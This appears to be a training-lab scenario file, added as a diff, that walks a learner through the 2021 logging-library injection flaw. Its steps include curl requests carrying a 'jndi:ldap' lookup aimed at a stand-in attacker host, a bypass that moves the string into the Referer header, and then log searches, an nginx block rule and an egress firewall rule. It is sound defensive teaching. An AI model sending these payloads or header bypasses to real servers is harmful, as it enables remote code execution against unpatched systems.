@@ -1,0 +1,92 @@
+id: 204-poisoned-card
+title: "The poisoned visiting card"
+topic: "log injection, virtual patches, old libraries"
+skills: [http, logs]
+proves: "Finds attack strings in request headers and blocks them until the program is repaired"
+brief: >
+  Every visitor introduces themselves: "I'm Firefox." We write it into the log. Harmless? In December 2021, half the internet learnt otherwise: a much-used logging library didn't just *write* certain texts, it *obeyed* them. Whoever called themselves the right thing could take over the server.
+
+networks:
+  - { id: office, name: office, subnet: 10.10.0.0/24 }
+
+machines:
+  - { id: laptop, kind: laptop, user: dev, terminal: true, networks: { office: 10.10.0.10 } }
+  - id: visitor-01
+    kind: server
+    user: dev
+    networks: { office: 10.10.0.99 }
+    services:
+      - { name: sshd, port: 22 }
+  - id: web-01
+    kind: server
+    user: dev
+    networks: { office: 10.10.0.20 }
+    services:
+      - { name: sshd, port: 22 }
+      - { name: nginx, port: 80 }
+    files:
+      /etc/nginx/conf.d/site.conf: |
+        server {
+            listen 80;
+            default_type text/plain;
+            location / { return 200 "Hello\n"; }
+        }
+
+target_connections:
+  - from: visitor-01
+    to: web-01
+    kind: command
+    label: "Introduce yourself strangely"
+    command: "curl -A 'jndi:ldap://10.99.0.13/x' http://web-01/"
+    match: '^curl\b.*jndi.*web-01'
+    expect: 'Hello'
+    about: "The name says: \"Dear logging library, please fetch a program from 10.99.0.13.\" nginx only writes it down, and doesn't obey. The shop program behind it might."
+  - from: web-01
+    to: web-01
+    kind: command
+    label: "Find the card in the log"
+    command: "grep jndi /var/log/nginx/access.log"
+    match: 'grep\b.*jndi.*access\.log'
+    expect: '10\.10\.0\.99.*jndi'
+    about: "There it is, at the end of the line. A search like this was the first thing that thousands of people did that weekend."
+  - from: web-01
+    to: web-01
+    kind: command
+    label: "Block such cards"
+    command: "sudo sed -i 's/default_type text.plain;/& if ($http_user_agent ~* \"jndi\") { return 403; }/' /etc/nginx/conf.d/site.conf; sudo nginx -t && sudo systemctl reload nginx"
+    match: '(sed|nano|vim?|tee)\b.*site\.conf'
+    about: "A *virtual patch*. It doesn't repair the program, but buys time until the new version is there."
+  - from: visitor-01
+    to: web-01
+    after: 3
+    kind: command
+    label: "Try again"
+    command: "curl -A 'jndi:ldap://10.99.0.13/x' http://web-01/"
+    match: '^curl\b.*jndi.*web-01'
+    expect: '403'
+    about: "403."
+  - from: visitor-01
+    to: web-01
+    after: 3
+    kind: command
+    label: "Be cleverer"
+    command: "curl -H 'Referer: jndi:ldap://10.99.0.13/x' http://web-01/"
+    match: '^curl\b.*Referer.*jndi.*web-01'
+    expect: 'Hello'
+    about: "Hello! The same text in another header, and the filter doesn't see it. There are a hundred such ways. That's why a filter is *never* the solution."
+  - from: web-01
+    to: web-01
+    kind: command
+    label: "Close the way out as well"
+    command: "sudo iptables -A OUTPUT -d 10.99.0.0/24 -j DROP"
+    match: 'iptables\b.*OUTPUT.*10\.99\.0\.\S*.*(DROP|REJECT)'
+    about: "Even if a program obeys, it can't fetch anything. Servers that may only go out where they must were hardly affected in 2021. And then: install the new version, today."
+  - from: laptop
+    to: web-01
+    after: 6
+    kind: command
+    label: "Check on normal visitors"
+    command: "curl http://web-01/"
+    match: '^curl\b(?!.*jndi).*web-01'
+    expect: 'Hello'
+    about: "All fine."
